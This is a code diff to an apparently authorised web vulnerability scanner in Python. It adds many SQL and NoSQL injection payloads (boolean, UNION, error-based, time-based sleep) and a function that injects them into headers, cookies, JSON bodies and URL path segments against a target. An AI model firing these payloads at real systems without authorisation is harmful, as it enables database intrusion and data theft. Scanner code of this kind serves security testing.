@@ -217,9 +217,29 @@ SQLI_PAYLOADS = [
     ("'; SELECT pg_sleep(5)--", "pg_sleep"),
     ("1 AND 1=1", "bool_true"),
     ("1 AND 1=2", "bool_false"),
+    # Boolean / DB-specific
+    ("' OR 1=1-- -", "or_true_dash"),
+    ("' OR '1'='1'-- -", "or_quoted_dash"),
+    ("' AND 1=1-- -", "and_true_dash"),
+    ("' AND 1=2-- -", "and_false_dash"),
+    ("' AND 1=1#", "and_true_hash"),
+    ("' AND 1=2#", "and_false_hash"),
+    ("'/**/OR/**/1=1--", "comment_or"),
+    ("'%20OR%201=1--", "space_encoded"),
+    ("' oR 1=1--", "case_mix"),
+    ("' UnIoN SeLeCt NULL--", "union_case"),
+    ("' UNION ALL SELECT NULL,NULL--", "union_all"),
+    ("' AND extractvalue(1,concat(0x7e,version()))--", "mysql_extract"),
+    ("' AND updatexml(1,concat(0x7e,version()),1)--", "mysql_updatexml"),
+    ("' AND 1=CAST((SELECT version()) AS int)--", "pg_cast"),
+    ("'||pg_sleep(3)||'", "pg_concat_sleep"),
+    ("' AND (SELECT 1 FROM (SELECT SLEEP(3))a)--", "mysql_subselect_sleep"),
+    ("';SELECT pg_sleep(3)--", "pg_sleep_semicolon"),
     # NoSQL
     ('{"$gt":""}', "nosql_gt"),
     ('{"$ne":null}', "nosql_ne"),
+    ("' || '1'=='1", "nosql_or"),
+    ("';return true;var x='", "nosql_js"),
 ]
 
 def _probe_value(session, url, param, value, timeout=12):
@@ -227,6 +247,9 @@ def _probe_value(session, url, param, value, timeout=12):
     if param["type"] == "get":
         return session.get(_with_param(url, param["name"], value),
                            verify=False, timeout=timeout)
+    if param["type"] == "json":
+        return session.post(url, json={param["name"]: value},
+                            verify=False, timeout=timeout)
     return session.post(url, data={param["name"]: value},
                         verify=False, timeout=timeout)
 
@@ -271,6 +294,71 @@ SQLI_PAYLOADS += [
     ("') OR 1=1--", "paren_or_true"),
     ("'||(SELECT 1)||'", "concat_probe"),
 ]
+
+SQLI_HEADERS = ["X-Forwarded-For", "X-Real-IP", "User-Agent", "Referer",
+                "X-Forwarded-Host"]
+
+
+def test_sqli_entrypoints(url: str, session: requests.Session):
+    """Test headers, cookies and path segments as SQLi entry points."""
+    payloads = ["'", "' OR 1=1-- -", "' AND 1=2-- -",
+                "' AND SLEEP(3)-- -", "'||pg_sleep(3)||'"]
+    try:
+        baseline = session.get(url, verify=False, timeout=10)
+        base_len = len(baseline.text or "")
+    except Exception:  # noqa: BLE001
+        return
+
+    for header in SQLI_HEADERS:
+        for payload in payloads:
+            try:
+                r = session.get(url, headers={header: payload},
+                                verify=False, timeout=10)
+            except Exception:  # noqa: BLE001
+                continue
+            for pattern in SQLI_ERROR_PATTERNS:
+                if re.search(pattern, r.text or "", re.IGNORECASE):
+                    finding("HIGH", f"SQL Injection via header {header}",
+                            url, payload, f"Pattern: {pattern} | {(r.text or '')[:250]}")
+                    break
+
+    try:
+        cookie_names = [c.name for c in session.cookies]
+    except Exception:  # noqa: BLE001
+        cookie_names = []
+    for name in cookie_names[:5]:
+        for payload in payloads[:3]:
+            try:
+                r = session.get(url, headers={"Cookie": f"{name}={payload}"},
+                                verify=False, timeout=10)
+            except Exception:  # noqa: BLE001
+                continue
+            for pattern in SQLI_ERROR_PATTERNS:
+                if re.search(pattern, r.text or "", re.IGNORECASE):
+                    finding("HIGH", f"SQL Injection via cookie {name}",
+                            url, payload, f"Pattern: {pattern}")
+                    break
+
+    # Numeric path segment: append quote variants and look for DB errors.
+    from urllib.parse import urlparse, urlunparse
+    parsed = urlparse(url)
+    segs = parsed.path.split("/")
+    idx = next((i for i, x in enumerate(segs) if x.isdigit()), None)
+    if idx is not None:
+        for suffix in ["'", "'--", "%27", "'||pg_sleep(3)||'"]:
+            inj = list(segs)
+            inj[idx] = inj[idx] + suffix
+            test_url = urlunparse(parsed._replace(path="/".join(inj)))
+            try:
+                r = session.get(test_url, verify=False, timeout=10)
+            except Exception:  # noqa: BLE001
+                continue
+            for pattern in SQLI_ERROR_PATTERNS:
+                if re.search(pattern, r.text or "", re.IGNORECASE):
+                    finding("HIGH", "SQL Injection via path segment", test_url,
+                            suffix, f"Pattern: {pattern}")
+                    break
+
 
 def test_sqli(url: str, session: requests.Session, params: List[Dict]):
     """Test for SQL injection via error detection, boolean and time-based."""
@@ -798,6 +886,7 @@ def run(targets: List[str], auth_token: str = None, oob_domain: str = None,
 
         test_xss(target, session, params)
         test_sqli(target, session, params)
+        test_sqli_entrypoints(target, session)
         test_xxe(target, session, oob=oob)
         test_ssti(target, session, params)
         test_path_traversal(target, session, params)
